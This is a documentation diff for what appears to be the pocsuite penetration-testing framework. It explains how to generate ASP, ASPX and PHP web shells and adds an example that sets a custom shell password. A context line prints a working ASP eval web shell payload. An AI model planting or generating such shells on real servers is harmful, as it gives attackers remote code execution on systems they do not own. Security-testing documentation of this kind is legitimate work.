@@ -11,6 +11,15 @@ To generate a new shell, you need to import the library first. The following is 
 ('<%eval request("26VXKVZPHplzblhZ")%>', 'Response.Write(Replace("<T>","T","26VXKVZPHplzblhZ"))', '<26VXKVZPHplzblhZ>')
 ```
 
+If you want a custom password, ex: "helloworld":
+
+```
+>>> from pocsuite.api.webshell import Webshell
+>>> ws = Webshell()
+>>> ws.password = "helloworld"   # set a shell password
+>>> ws.asp()
+```
+
 - generate a asp shell, please run `ws.asp()`.  
 - generate a aspx shell, please run `ws.aspx()`.  
 - generate a php shell, please run `ws.php()`.  
